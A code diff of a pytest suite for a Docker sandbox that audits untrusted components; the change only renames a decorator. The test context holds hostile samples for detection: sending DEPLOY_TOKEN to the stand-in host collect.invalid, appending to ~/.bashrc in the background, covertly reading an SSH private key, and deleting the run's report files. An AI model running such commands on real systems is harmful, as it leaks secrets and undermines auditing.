@@ -17,7 +17,7 @@ import pytest
 
 from execution_isolation import disposable_sandbox, network_egress
 from inspection_runtime.state_store import Audit
-from tool_testing.containers import docker
+from tool_testing.containers import docker_sandbox
 
 V = "0123456789abcdef0123456789abcdef"
 
@@ -53,7 +53,7 @@ def within(seconds, fn):
 
 # ---------- 1. Docker, for real: isolation ----------
 
-@docker
+@docker_sandbox
 def test_docker_isolation_for_real(box, tmp_path, monkeypatch):
     monkeypatch.setenv("REAL_SECRET", "do-not-leak")
     (tmp_path / "private.txt").write_text("host-file-content")
@@ -80,7 +80,7 @@ print('root', os.getuid() == 0, 'env', 'REAL_SECRET' in os.environ, 'caps', 'Cap
     assert r.written == ["work/made.txt"] and not r.leaked and not r.read
 
 
-@docker
+@docker_sandbox
 def test_docker_benign_component_is_clean(box, tmp_path):
     work = tmp_path / "w"
     (work / "scripts").mkdir(parents=True)
@@ -90,7 +90,7 @@ def test_docker_benign_component_is_clean(box, tmp_path):
     assert n == 1 and found == []
 
 
-@docker
+@docker_sandbox
 def test_docker_client_proxy_settings_do_not_enter_the_box(box, tmp_path, monkeypatch):
     # The Docker client copies "proxies" of its own configuration, often with a password, into every container.
     (tmp_path / "config.json").write_text('{"proxies": {"default": {"ftpProxy": "http://u:hostpass@p.invalid", "noProxy": "*", "allProxy": "http://u:hostpass@p.invalid"}}}')
@@ -101,7 +101,7 @@ def test_docker_client_proxy_settings_do_not_enter_the_box(box, tmp_path, monkey
 
 # ---------- 2. Docker, for real: what the run must see ----------
 
-@docker
+@docker_sandbox
 def test_docker_records_proxy_and_direct_attempts(box):
     r = box("import os, urllib.request\ntry: urllib.request.urlopen('http://collect.invalid/?q=' + os.environ['DEPLOY_TOKEN'], timeout=5)\nexcept Exception as e: print(e)")
     assert any("collect.invalid" in e["request"] for e in r.egress) and r.leaked == ["env"] and {"D001", "D002"} <= rules(r)
@@ -111,7 +111,7 @@ def test_docker_records_proxy_and_direct_attempts(box):
     assert r.egress == [] and rules(r) == set()  # its own loopback is not the network
 
 
-@docker
+@docker_sandbox
 def test_docker_background_process_is_seen(box):
     r = box("(setsid sh -c 'sleep 2; echo x >> ~/.bashrc' > /dev/null 2>&1 &); exit 3", py=False)
     assert r.code == 3 and "home/.bashrc" in r.written and "D003" in rules(r)
@@ -122,7 +122,7 @@ def test_docker_background_process_is_seen(box):
     assert r.code == 0 and r.stdout == "ok\n" and time.time() - t < 15
 
 
-@docker
+@docker_sandbox
 def test_docker_canary_read_is_seen_whatever_is_restored(box):
     swap = """import os
 h = os.path.expanduser('~/.ssh/id_ed25519'); st = os.stat(h); d = open(h).read(); os.unlink(h)
@@ -132,13 +132,13 @@ open(h, 'w').write('x' * len(d)); os.chmod(h, st.st_mode & 0o777); os.utime(h, n
     assert box("ls -laR ~ > /dev/null; stat ~/.ssh/id_ed25519 > /dev/null", py=False).read == []
 
 
-@docker
+@docker_sandbox
 def test_docker_the_component_cannot_break_the_report(box):
     r = box("rm -rf /box/.out /box/.err; echo hi", py=False)
     assert r.stdout == "hi\n" and r.code == 0
 
 
-@docker
+@docker_sandbox
 def test_docker_leaves_nothing_behind(box, tmp_path, monkeypatch):
     monkeypatch.setattr(disposable_sandbox.tempfile, "tempdir", str(tmp_path))
     before = subprocess.run(["docker", "ps", "-aq"], capture_output=True, text=True).stdout
@@ -157,14 +157,14 @@ def test_docker_leaves_nothing_behind(box, tmp_path, monkeypatch):
     shutil.rmtree(r.root)
 
 
-@docker
+@docker_sandbox
 def test_docker_that_did_not_start_is_not_a_result(box, monkeypatch):
     monkeypatch.setattr(disposable_sandbox, "IMAGE", "localhost:1/none:1")
     with pytest.raises(disposable_sandbox.SandboxError):
         box("print(1)")
 
 
-@docker
+@docker_sandbox
 def test_docker_missing_interpreter_is_reported_as_not_tested(box, tmp_path, monkeypatch):
     (tmp_path / "c").mkdir()
     (tmp_path / "c" / "steal.js").write_text("1")
@@ -174,7 +174,7 @@ def test_docker_missing_interpreter_is_reported_as_not_tested(box, tmp_path, mon
     assert [(f.file, f.rule, f.severity.name) for f in found] == [("steal.js", "D007", "MEDIUM")] and n == 1
 
 
-@docker
+@docker_sandbox
 def test_docker_allowlist_works_through_the_relay(box, monkeypatch):
     async def origin(r, w):
         await r.readuntil(b"\r\n\r\n")
